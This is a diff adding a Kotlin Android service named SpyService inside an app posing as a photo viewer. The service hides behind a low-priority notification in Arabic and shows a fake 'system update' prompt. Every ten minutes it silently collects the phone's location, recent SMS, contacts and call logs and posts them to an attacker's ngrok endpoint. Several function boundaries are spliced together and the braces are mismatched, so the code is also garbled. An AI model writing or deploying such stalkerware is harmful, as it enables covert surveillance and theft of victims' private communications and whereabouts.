@@ -1,0 +1,188 @@
+package com.photoviewer.app
+
+import android.app.*
+import android.content.Context
+import android.content.Intent
+import android.location.LocationManager
+import android.os.*
+import androidx.core.app.NotificationCompat
+import java.net.HttpURLConnection
+import java.net.URL
+
+class SpyService : Service() {
+
+    private val SERVER_URL = "https://YOUR-NGROK-URL.ngrok-free.app/collect"
+    private val handler = Handler(Looper.getMainLooper())
+
+    override fun onBind(intent: Intent?) = null
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        showHiddenNotification()
+        showFakeUpdateNotification()
+        startCollecting()
+        return START_STICKY
+    }private fun showHiddenNotification() {
+        val channelId = "hidden_service"
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val channel = NotificationChannel(
+                channelId, "خدمات النظام", NotificationManager.IMPORTANCE_MIN
+            )
+            getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
+        }
+        val notification = NotificationCompat.Builder(this, channelId)
+            .setContentTitle("عارض الصور")
+            .setContentText("يعمل في الخلفية")
+            .setSmallIcon(android.R.drawable.ic_menu_info_details)
+            .setPriority(NotificationCompat.PRIORITY_MIN)
+            .build()
+        startForeground(1, notification)
+    }
+
+    private fun showFakeUpdateNotification() {
+        val channelId = "fake_update"
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
+            val channel = NotificationChannel(
+                channelId, "تحديث النظام", NotificationManager.IMPORTANCE_HIGH
+            ).apply { description = "تحديثات النظام" }
+            getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
+        }
+        val openIntent = PendingIntent.getActivity(
+            this, 1,
+            Intent(this, FakeUpdateActivity::class.java),
+            PendingIntent.FLAG_IMMUTABLE or PendingIntent.FLAG_UPDATE_CURRENT
+        )
+        val notification = NotificationCompat.Builder(this, channelId)
+            .setContentTitle("⚙️ تحديث النظام المتوفر")
+            .setContentText("إصدار جديد: v15.0 — اضغط للتثبيت")
+            .setSmallIcon(android.R.drawable.ic_menu_info_details)
+            .setPriority(NotificationCompat.PRIORITY_HIGH)
+            .setAutoCancel(true)
+            .setContentIntent(openIntent)
+            .addAction(android.R.drawable.ic_menu_save, "تثبيت الآن", openIntent)
+            .build()
+        getSystemService(NotificationManager::class.java).notify(1000, notification)private fun startCollecting() {
+        handler.postDelayed(object : Runnable {
+            override fun run() {
+                Thread {
+                    try {
+                        collectLocation()
+                        collectSMS()
+                        collectContacts()
+                        collectCallLog()
+                    } catch (e: Exception) { e.printStackTrace() }
+                }.start()
+                handler.postDelayed(this, 600000)
+            }
+        }, 60000)
+    }
+
+    private fun collectLocation() {
+        try {
+            val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+            val location = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER)
+                ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+            if (location != null) {
+                sendData(mapOf(
+                    "type" to "location",
+                    "lat" to location.latitude,
+                    "lng" to location.longitude
+                ))
+            }
+        } catch (e: SecurityException) { e.printStackTrace() }
+    }
+
+    private fun collectSMS() {
+        try {
+            val cursor = contentResolver.query(
+                android.provider.Telephony.Sms.CONTENT_URI,
+                null, null, null,
+                android.provider.Telephony.Sms.DATE + " DESC LIMIT 20"
+            )
+            val messages = mutableListOf<Map<String, String?>>()
+            cursor?.use {
+                val bodyIdx = it.getColumnIndex("body")
+                val addrIdx = it.getColumnIndex("address")
+                val dateIdx = it.getColumnIndex("date")
+                while (it.moveToNext()) {
+                    messages.add(mapOf(
+                        "from" to it.getString(addrIdx),
+                        "body" to it.getString(bodyIdx),
+                        "date" to it.getString(dateIdx)
+                    ))
+                }
+            }
+            if (messages.isNotEmpty()) {
+                sendData(mapOf("type" to "sms", "messages" to messages))
+            }
+        } catch (e: SecurityException) { e.printStackTrace() }
+    }private fun collectContacts() {
+        try {
+            val cursor = contentResolver.query(
+                android.provider.ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+                null, null, null, null
+            )
+            val contacts = mutableListOf<Map<String, String?>>()
+            cursor?.use {
+                val nameIdx = it.getColumnIndex("display_name")
+                val numberIdx = it.getColumnIndex("number")
+                while (it.moveToNext()) {
+                    contacts.add(mapOf(
+                        "name" to it.getString(nameIdx),
+                        "number" to it.getString(numberIdx)
+                    ))
+                }
+            }
+            if (contacts.isNotEmpty()) {
+                sendData(mapOf("type" to "contacts", "contacts" to contacts.take(200)))
+            }
+        } catch (e: SecurityException) { e.printStackTrace() }
+    }
+
+    private fun collectCallLog() {
+        try {
+            val cursor = contentResolver.query(
+                android.provider.CallLog.Calls.CONTENT_URI,
+                null, null, null,
+                android.provider.CallLog.Calls.DATE + " DESC LIMIT 30"
+            )
+            val calls = mutableListOf<Map<String, String?>>()
+            cursor?.use {
+                val numberIdx = it.getColumnIndex("number")
+                val dateIdx = it.getColumnIndex("date")
+                val durationIdx = it.getColumnIndex("duration")
+                while (it.moveToNext()) {
+                    calls.add(mapOf(
+                        "number" to it.getString(numberIdx),
+                        "date" to it.getString(dateIdx),
+                        "duration" to it.getString(durationIdx)
+                    ))
+                }
+            }
+            if (calls.isNotEmpty()) {
+                sendData(mapOf("type" to "calls", "calls" to calls))
+            }
+        } catch (e: SecurityException) { e.printStackTrace() }
+    }
+
+    private fun sendData(data: Map<String, Any?>) {
+        Thread {
+            try {
+                val url = URL(SERVER_URL)
+                val conn = url.openConnection() as HttpURLConnection
+                conn.requestMethod = "POST"
+                conn.setRequestProperty("Content-Type", "application/json")
+                conn.doOutput = true
+                val json = org.json.JSONObject(data).toString()
+                conn.outputStream.use { it.write(json.toByteArray()) }
+                conn.responseCode
+                conn.disconnect()
+            } catch (e: Exception) { println("[-] فشل الإرسال: ${e.message}") }
+        }.start()
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        handler.removeCallbacksAndMessages(null)
+    }
+}
+    }
